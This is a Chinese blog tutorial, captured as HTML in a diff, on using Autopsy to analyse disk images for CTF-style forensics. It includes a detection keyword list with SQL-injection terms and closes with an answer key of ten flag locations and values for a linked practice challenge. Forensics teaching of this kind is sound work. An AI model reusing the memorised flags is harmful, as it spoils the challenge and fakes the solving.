@@ -1,0 +1,354 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>Autopsy的使用方法 | BenD</title><meta name="author" content="Benben Dan"><meta name="copyright" content="Benben Dan"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="Autopsy的使用方法kali中使用方法 先在终端中启动这个程序，然后会生成一个9999端口的网站，直接点击访问  点击New Case 创建案例  因为原本是英文的，所以直接翻译了，然后这个地方案件名称、描述，调查员姓名（只填a即可）都可以随便填，看你自己，   中译一下，方便查看，直接Add Host添加主机  1. 核心设置项 Host Name（主机名）: 必填项。给这台设备起个名字，比">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Autopsy的使用方法">
+<meta property="og:url" content="https://benbenbendang.github.io/2026/01/31/Autopsy%E7%9A%84%E4%BD%BF%E7%94%A8%E6%96%B9%E6%B3%95/index.html">
+<meta property="og:site_name" content="BenD">
+<meta property="og:description" content="Autopsy的使用方法kali中使用方法 先在终端中启动这个程序，然后会生成一个9999端口的网站，直接点击访问  点击New Case 创建案例  因为原本是英文的，所以直接翻译了，然后这个地方案件名称、描述，调查员姓名（只填a即可）都可以随便填，看你自己，   中译一下，方便查看，直接Add Host添加主机  1. 核心设置项 Host Name（主机名）: 必填项。给这台设备起个名字，比">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://benbenbendang.github.io/img/bj/67.webp">
+<meta property="article:published_time" content="2026-01-30T17:38:54.000Z">
+<meta property="article:modified_time" content="2026-01-30T17:41:38.078Z">
+<meta property="article:author" content="Benben Dan">
+<meta property="article:tag" content="CTF">
+<meta property="article:tag" content="网络安全">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://benbenbendang.github.io/img/bj/67.webp"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "Autopsy的使用方法",
+  "url": "https://benbenbendang.github.io/2026/01/31/Autopsy%E7%9A%84%E4%BD%BF%E7%94%A8%E6%96%B9%E6%B3%95/",
+  "image": "https://benbenbendang.github.io/img/bj/67.webp",
+  "datePublished": "2026-01-30T17:38:54.000Z",
+  "dateModified": "2026-01-30T17:41:38.078Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "Benben Dan",
+      "url": "https://benbenbendang.github.io"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/img/favicon.png"><link rel="canonical" href="https://benbenbendang.github.io/2026/01/31/Autopsy%E7%9A%84%E4%BD%BF%E7%94%A8%E6%96%B9%E6%B3%95/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><meta name="baidu-site-verification" content="codeva-WJhT8sj3hI"/><meta name="msvalidate.01" content="F48817DE29E43EA65CF0D518491CDBD3"/><meta name="google-site-verification" content="nQegXKxlnFI0pUsI2t25lIl5bzySDG0df5AJ_bJYrjM"/><link rel="stylesheet" href="/css/index.css?v=5.5.3"><link rel="stylesheet" href="https://cdn.bootcdn.net/ajax/libs/font-awesome/6.4.2/css/all.min.css"><link rel="stylesheet" href="/css/snackbar.min.css" media="print" onload="this.media='all'"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        if (!ttl) return
+        const expiry = Date.now() + ttl * 86400000
+        localStorage.setItem(key, JSON.stringify({ value, expiry }))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return undefined
+        const { value, expiry } = JSON.parse(itemStr)
+        if (Date.now() > expiry) {
+          localStorage.removeItem(key)
+          return undefined
+        }
+        return value
+      }
+    }
+
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => new Promise((resolve, reject) => {
+        const script = document.createElement('script')
+        script.src = url
+        script.async = true
+        Object.entries(attr).forEach(([key, val]) => script.setAttribute(key, val))
+        script.onload = script.onreadystatechange = () => {
+          if (!script.readyState || /loaded|complete/.test(script.readyState)) resolve()
+        }
+        script.onerror = reject
+        document.head.appendChild(script)
+      }),
+      getCSS: (url, id) => new Promise((resolve, reject) => {
+        const link = document.createElement('link')
+        link.rel = 'stylesheet'
+        link.href = url
+        if (id) link.id = id
+        link.onload = link.onreadystatechange = () => {
+          if (!link.readyState || /loaded|complete/.test(link.readyState)) resolve()
+        }
+        link.onerror = reject
+        document.head.appendChild(link)
+      }),
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!true && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const activateDarkMode = () => {
+        document.documentElement.setAttribute('data-theme', 'dark')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.setAttribute('data-theme', 'light')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: undefined,
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":false},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'null',
+  Snackbar: {"chs_to_cht":"已切换为繁体中文","cht_to_chs":"已切换为简体中文","day_to_night":"已切换为深色模式","night_to_day":"已切换为浅色模式","bgLight":"#49b1f5","bgDark":"#1f1f1f","position":"bottom-left"},
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid@4.12.0/dist/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: true,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: 'Autopsy的使用方法',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><link rel="stylesheet" href="/css/custom.css?v=20260612-glass"><link rel="stylesheet" href="/css/custom.css?v=20260627-site-assets"><link rel="stylesheet" href="/css/APlayer.min.css"><script src="/js/APlayer.min.js"></script><meta name="generator" content="Hexo 8.1.1"></head><body><div class="bg-animation" id="web_bg" style="background-image: url(/img/1.webp);"></div><div class="post" id="body-wrap"><header class="post-bg" id="page-header" style="background-image: url(/img/bj/67.webp);"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><span class="site-name">BenD</span></a><a class="nav-page-title" href="/"><span class="site-name">Autopsy的使用方法</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"></div></nav><div id="post-info"><h1 class="post-title">Autopsy的使用方法</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-01-30T17:38:54.000Z" title="发表于 2026-01-31 01:38:54">2026-01-31</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-01-30T17:41:38.078Z" title="更新于 2026-01-31 01:41:38">2026-01-31</time></span></div><div class="meta-secondline"></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><h1 id="Autopsy的使用方法"><a href="#Autopsy的使用方法" class="headerlink" title="Autopsy的使用方法"></a>Autopsy的使用方法</h1><h2 id="kali中使用方法"><a href="#kali中使用方法" class="headerlink" title="kali中使用方法"></a>kali中使用方法</h2><p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/uHSYh19cUBv6ktM.png" alt="image-20260128152210334"></p>
+<p>先在终端中启动这个程序，然后会生成一个9999端口的网站，直接点击访问</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/5k7n4MqIhsmzPRa.png" alt="image-20260128152256307"></p>
+<p>点击New Case 创建案例</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/kbmSozhgCOrfJvL.png" alt="image-20260128152545740"></p>
+<p>因为原本是英文的，所以直接翻译了，然后这个地方案件名称、描述，调查员姓名（只填a即可）都可以随便填，看你自己，</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/x9fWcrBTPKgReDj.png" alt="image-20260128152745386"></p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/JOrPyiHNQs9txGR.png" alt="image-20260128152819766"></p>
+<p>中译一下，方便查看，直接Add Host添加主机</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/1kAD97eZvcwdEUJ.png" alt="image-20260128152916560"></p>
+<h3 id="1-核心设置项"><a href="#1-核心设置项" class="headerlink" title="1. 核心设置项"></a>1. 核心设置项</h3><ul>
+<li><strong>Host Name（主机名）</strong>: 必填项。给这台设备起个名字，比如 <code>host1</code> 或 <code>target_pc</code>。只能包含字母、数字和符号。</li>
+<li><strong>Description（描述）</strong>: 选填。简单备注一下这台设备是什么，例如“嫌疑人的办公电脑”。</li>
+</ul>
+<h3 id="2-时间与同步设置（对取证非常重要）"><a href="#2-时间与同步设置（对取证非常重要）" class="headerlink" title="2. 时间与同步设置（对取证非常重要）"></a>2. 时间与同步设置（对取证非常重要）</h3><ul>
+<li><strong>Time zone（时区）</strong>: 选填。如果你知道原设备所在的时区，可以在这里设置（例如 <code>GMT+8</code>）。这能确保你后续在 <strong>Timeline（时间线）</strong> 分析中看到的是准确的当地时间。</li>
+<li><strong>Timeskew Adjustment（时间偏移调整）</strong>: 选填。如果原设备的系统时间比准确时间快了或慢了，你可以在这里输入秒数进行补偿（例如快了 10 秒，就填 <code>-10</code>）。</li>
+</ul>
+<h3 id="3-进阶数据库（做-CTF-或常规取证可选）"><a href="#3-进阶数据库（做-CTF-或常规取证可选）" class="headerlink" title="3. 进阶数据库（做 CTF 或常规取证可选）"></a>3. 进阶数据库（做 CTF 或常规取证可选）</h3><ul>
+<li><strong>Path of Alert Hash Database（报警哈希数据库）</strong>: 选填。如果你有一个已知恶意软件（如木马、病毒）的 MD5 列表，导入后，Autopsy 会在分析时自动高亮匹配到的危险文件。</li>
+<li><strong>Path of Ignore Hash Database（忽略哈希数据库）</strong>: 选填。通常导入系统常用文件（如 Windows 标准 DLL）的哈希值，这样分析时就可以过滤掉这些“已知安全”的文件，减少干扰。</li>
+</ul>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/ZRTaUmoCbX5cjB8.png" alt="image-20260128153130460"></p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/gloyb1Auc9JqpFP.png" alt="image-20260128153152713"></p>
+<p>这里正常点击添加图像即可</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/QcKadCYM75lt3ZW.png" alt="image-20260128160726872"></p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/Nj4Q3fuSWlgaDUp.png" alt="image-20260128160715737"></p>
+<p>点击添加图像</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/rBCpu4Uye132is8.png" alt="image-20260128160812612"></p>
+<p>这个地方有几个注意点，</p>
+<p><strong>1.路径不能有中文，不能在root中，尽量放在普通用户的文件夹中</strong></p>
+<p><strong>2.Type得改为Partition，Autopsy 2 比较老，有时会卡在第一个分区上</strong></p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/9domqwcGIzyUiOk.png" alt="image-20260128161018725"></p>
+<p>改完后点击next</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/mTYnU1ec96dtShw.png" alt="image-20260128161045612"></p>
+<p>ADD添加</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/YfAQI8M1Lc2kpXU.png" alt="image-20260128161107047"></p>
+<p>到这一步就完成了，点击ok即可</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/hFcoUTBnYA5qpsj.png" alt="image-20260128161151001"></p>
+<p>出现这个就代表读取完成，点击Analyze分析镜像即可</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/fmDTgN365lAjJz1.png" alt="image-20260128161236073"></p>
+<h3 id="疑难解惑（Linux）"><a href="#疑难解惑（Linux）" class="headerlink" title="疑难解惑（Linux）"></a>疑难解惑（Linux）</h3><p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/ZEIWX6C5PfSDhY7.png" alt="image-20260128161351313"></p>
+<p><strong>问题所在：</strong> 在 Kali 中，<code>/root</code> 文件夹的权限级别非常高。虽然你可能在用 root 权限跑 Autopsy，但 Autopsy 的 Web 服务后台在校验路径时，往往无法正确跨越 <code>/root</code> 的权限边界。</p>
+<p><strong>解决方法：</strong> 把你的所有镜像文件（<code>123.E01</code> 到 <code>123.E04</code>）移动到一个普通用户有权访问的目录，</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/TvAswXnFk3URpjy.png" alt="image-20260128161430309"></p>
+<p>这意味着你之前的操作实际上已经<strong>成功让 Autopsy 识别并链接了镜像</strong>，但因为你重复提交，导致它在案例目录里发现了一个同名的链接文件。</p>
+<h4 id="点击Analyze里面没有文件情况"><a href="#点击Analyze里面没有文件情况" class="headerlink" title="点击Analyze里面没有文件情况"></a><strong>点击Analyze里面没有文件情况</strong></h4><p>核心原因：偏移量（Offset）不匹配</p>
+<p>制作的是整盘镜像（Disk Image），通常第一个分区是系统保留分区（非常小，且没有文件系统），而真正的 C 盘在后面的扇区。Autopsy 2.x 太老了，它无法自动跳转到正确的分区位置。</p>
+<h5 id="第一步：在终端找到真正的分区起始位置"><a href="#第一步：在终端找到真正的分区起始位置" class="headerlink" title="第一步：在终端找到真正的分区起始位置"></a>第一步：在终端找到真正的分区起始位置</h5><p>回到你的 Kali 终端，使用 <code>mmls</code> 命令查看镜像的分区布局：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">mmls /home/kali/forensics/312/123.E01</span><br></pre></td></tr></table></figure>
+
+<p>寻找 <strong>“NTFS”</strong> 或 <strong>“Win95 FAT32”</strong> 所在的那一行，记下它对应的 <strong>“Start”</strong> 这一列的数字（比如 <code>2048</code> 或 <code>128000</code>）。</p>
+<h5 id="第二步：在-Autopsy-中重新添加该分区"><a href="#第二步：在-Autopsy-中重新添加该分区" class="headerlink" title="第二步：在 Autopsy 中重新添加该分区"></a>第二步：在 Autopsy 中重新添加该分区</h5><ol>
+<li>点击顶部的 <strong>CLOSE</strong> 或回到 <strong>HOST MANAGER</strong>。</li>
+<li>再次点击 <strong>ADD IMAGE FILE</strong>。</li>
+<li><strong>路径</strong> 依然填：<code>/home/kali/forensics/312/123.E01</code>。</li>
+<li><strong>关键步骤</strong>：在 <strong>Type</strong> 处选择 <strong>Partition</strong>（而不是之前的 Disk）。</li>
+<li>点击 Next 后，系统会多出一个选项问你 <strong>“Import Method”</strong>。</li>
+<li>在后续页面中，会有一个框让你填偏移量，把刚才记下的 <strong>Start 扇区数</strong> 填进去。</li>
+</ol>
+<h2 id="Windows中使用方法"><a href="#Windows中使用方法" class="headerlink" title="Windows中使用方法"></a>Windows中使用方法</h2><p>下载链接</p>
+<p><a target="_blank" rel="noopener" href="https://www.autopsy.com/download/">https://www.autopsy.com/download/</a></p>
+<p>正常安装</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/GqslHRUyIibZnxW.png" alt="image-20260128163148609"></p>
+<p>点击new case创建案例</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/hXOMYfxdmtunlUr.png" alt="image-20260128163214809"></p>
+<p>Case Name输入名称，然后给一个保存路径</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/fMge9y2spSkvPD4.png" alt="image-20260128163258539"></p>
+<p>这个地方随便填，然后点击finish继续</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/TiyEaPINF26SAhn.png" alt="image-20260128163323390"></p>
+<p>创建镜像环境</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/HYbW4gy9xqFrdBK.png" alt="image-20260128163402274"></p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/aZchvRr3qwK7jWY.png" alt="image-20260128163416793"></p>
+<p>这一步直接下一步&#x2F;next即可</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/saAJvLCfSzKMWTw.png" alt="image-20260128163438335"></p>
+<h3 id="1-Disk-Image-or-VM-File（磁盘镜像或虚拟机文件）"><a href="#1-Disk-Image-or-VM-File（磁盘镜像或虚拟机文件）" class="headerlink" title="1. Disk Image or VM File（磁盘镜像或虚拟机文件）"></a>1. <strong>Disk Image or VM File（磁盘镜像或虚拟机文件）</strong></h3><p>它支持：</p>
+<ul>
+<li><strong>E01</strong>、Raw (dd)、.img 格式。</li>
+<li>虚拟机文件（如 .vmdk, .vhd）。</li>
+<li><strong>优势</strong>：它会自动解析分区表，不用手动去算“偏移量”。</li>
+</ul>
+<h3 id="2-Local-Disk（本地磁盘）"><a href="#2-Local-Disk（本地磁盘）" class="headerlink" title="2. Local Disk（本地磁盘）"></a>2. <strong>Local Disk（本地磁盘）</strong></h3><p>直接分析你电脑上插着的物理硬盘、U 盘或 SD 卡。在真实取证中，这需要配合“物理写保护锁”使用，防止数据被修改。</p>
+<h3 id="3-Logical-Files（逻辑文件）"><a href="#3-Logical-Files（逻辑文件）" class="headerlink" title="3. Logical Files（逻辑文件）"></a>3. <strong>Logical Files（逻辑文件）</strong></h3><p>如果你不需要分析整个磁盘，只想分析某个文件夹里的几个文件，选这个。它不会扫描删除的文件或未分配空间。</p>
+<h3 id="4-Unallocated-Space-Image-File（未分配空间镜像）"><a href="#4-Unallocated-Space-Image-File（未分配空间镜像）" class="headerlink" title="4. Unallocated Space Image File（未分配空间镜像）"></a>4. <strong>Unallocated Space Image File（未分配空间镜像）</strong></h3><p>专门用于分析“残留碎片”。如果你之前用 DumpIt 导出的内存镜像，或者从磁盘中提取的“自由空间”碎片，选这个。</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/JsNvEB73TSpaPV5.png" alt="image-20260128163620879"></p>
+<p>选中需要取证的镜像</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/fhuw6AqE2rxV7jd.png" alt="image-20260128163750949"></p>
+<p><strong>Recent Activity（最近活动）</strong>:</p>
+<ul>
+<li><strong>作用</strong>：自动提取浏览器历史记录（Chrome&#x2F;Edge 等）、下载记录、搜索历史和最近打开的文档。</li>
+<li><strong>对你的意义</strong>：如果你在分析被黑客攻击的服务器，这个模块能帮你找到黑客是否通过浏览器下载过渗透工具或访问过特定的恶意 URL。</li>
+</ul>
+<p><strong>File Type Identification（文件类型识别）</strong>:</p>
+<ul>
+<li><strong>作用</strong>：通过文件的二进制特征（Magic Number）来判断文件类型，而不是看后缀名。</li>
+<li><strong>对你的意义</strong>：如果攻击者把一个 WebShell（如 <code>shell.php</code>）改名为 <code>logo.jpg</code> 上传，这个模块能一眼识别出它其实是一个脚本文件。</li>
+</ul>
+<p><strong>Keyword Search（关键字搜索）</strong>:</p>
+<ul>
+<li><strong>作用</strong>：扫描全盘的文本内容。</li>
+<li><strong>建议</strong>：点击它，然后在右侧设置中输入一些关键词，比如 <code>flag{</code>、<code>union select</code>（SQL注入常用词）或你的数据库名。</li>
+</ul>
+<p><strong>PhotoRec Carver（照片雕刻器）</strong>:</p>
+<ul>
+<li><strong>作用</strong>：从“未分配空间”（已删除区域）中强行恢复图片文件。</li>
+<li><strong>注意</strong>：这个模块运行非常慢，如果你不急着找被删掉的图片，可以先取消勾选以节省时间。</li>
+</ul>
+<p><strong>Email Parser（邮件解析器）</strong>:</p>
+<ul>
+<li><strong>作用</strong>：如果镜像里有 Outlook 或 Thunderbird 的邮件库，它会自动把邮件内容、附件和联系人提取出来。</li>
+</ul>
+<p><strong>建议默认全选即可</strong></p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/xcaH3zsAQpkeXIn.png" alt="image-20260128165045613"></p>
+<p>加载镜像中，等加载完即可</p>
+<p><img src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="https://s2.loli.net/2026/01/28/XrTAIPBwOhGm4DC.png" alt="image-20260128165241396"></p>
+<p>到这里就基本上完成了，剩下的就是去找flag了，单机取证主要还是要找，根据题目要求去找即可</p>
+<h1 id="列题"><a href="#列题" class="headerlink" title="列题"></a>列题</h1><p>可供参考<br>链接：<a target="_blank" rel="noopener" href="https://pan.quark.cn/s/8ccbeda7ec64">https://pan.quark.cn/s/8ccbeda7ec64</a><br>提取码：kEST</p>
+<p>flag1.在回收站</p>
+<p>flag{G001}</p>
+<p>flag2在C&#x2F;Windwos&#x2F;addins中</p>
+<p>flag{333G}</p>
+<p>flag3在用户&#x2F;Sun&#x2F;我的图片</p>
+<p>flag3{222G00e}</p>
+<p>flag4在C&#x2F;inetpub&#x2F;temp</p>
+<p>flag4{QWEEE}</p>
+<p>flag5在C&#x2F;Windows&#x2F;Web&#x2F;Wallpaper&#x2F;人物</p>
+<p>flag5{xxx_1}</p>
+<p>flag6在C&#x2F;windows&#x2F;Temp&#x2F;vgauthsvclog.txt</p>
+<p>flag6{xxx_111}</p>
+<p>flag7在用户&#x2F;Sun&#x2F;w.jnt</p>
+<p>flag{hell0_G}</p>
+<p>flag8在C&#x2F;Windows&#x2F;debug&#x2F;shell.php</p>
+<p>flag8{Bend_QQ}</p>
+<p>flag9在流量包中</p>
+<p>flag{gfa_CTF_L}</p>
+<p>flag10 在用户&#x2F;Sun&#x2F;AppData&#x2F;Local&#x2F;Temp</p>
+<p>flag{GG_TXF}</p>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>文章作者: </span><span class="post-copyright-info"><a href="https://benbenbendang.github.io">Benben Dan</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>文章链接: </span><span class="post-copyright-info"><a href="https://benbenbendang.github.io/2026/01/31/Autopsy%E7%9A%84%E4%BD%BF%E7%94%A8%E6%96%B9%E6%B3%95/">https://benbenbendang.github.io/2026/01/31/Autopsy%E7%9A%84%E4%BD%BF%E7%94%A8%E6%96%B9%E6%B3%95/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>版权声明: </span><span class="post-copyright-info">本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank">CC BY-NC-SA 4.0</a> 许可协议。转载请注明来源 <a href="https://benbenbendang.github.io" target="_blank">BenD</a>！</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/CTF/">CTF</a><a class="post-meta__tags" href="/tags/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/">网络安全</a></div><div class="post-share"><div class="social-share" data-image="/img/bj/67.webp" data-sites="facebook,x,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related" href="/2026/02/06/%E4%B8%93%E4%B8%9A%E7%BD%91%E5%9D%80%E7%9B%AE%E5%BD%95%E6%89%AB%E6%8F%8F%E5%B7%A5%E5%85%B7%E7%94%A8%E6%88%B7%E6%89%8B%E5%86%8C/" title="专业网址目录扫描工具用户手册"><img class="cover" src="data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" data-lazy-src="/img/bj/09.webp" onerror="onerror=null;src='/img/404.jpg'" alt="cover of previous post"><div class="info"><div class="info-1"><div class="info-item-1">上一篇</div><div class="info-item-2">专业网址目录扫描工具用户手册</div></div><div class="info-2"><div class="info-item-1">项目地址：https://github.com/benbenbendang/WebScan-Pro WebScan Pro - 专业网址目录扫描工具用户手册1. 工具概述与价值主张WebScan Pro 是一款专为安全研究人员和渗透测试工程师设计的高性能网站目录扫描工具。它采用模块化架构设计，结合了强大的多线程扫描引擎与直观的图形用户界面（GUI），旨在帮助用户快速、准确地发现目标网站的隐藏资源、未授权访问接口及敏感文件。  核心价值 高效发现：基于连接池技术的多线程并发扫描，大幅提升扫描速度。 灵活易用：同时提供专业的命令行（CLI）模式和现代化的图形界面（GUI），满足不同场景需求。 智能监控：实时可视化展示扫描进度、状态码分布及网络响应情况。 国际化支持：内置中英文双语界面，一键切换，打破语言障碍。   2. 系统要求与安装部署步骤2.1 系统环境要求 操作系统：Windows 10&#x2F;11, macOS, Linux (Ubuntu&#x2F;CentOS等) 运行环境：Python 3.6 及以上版本 依赖库：PyQt6, requests, rich, col...</div></div></div></a><a class="pagination-related" href="/2026/01/23/HTB-Imagery-WP/" title="HTB-Imagery-WP"><img class="cover" 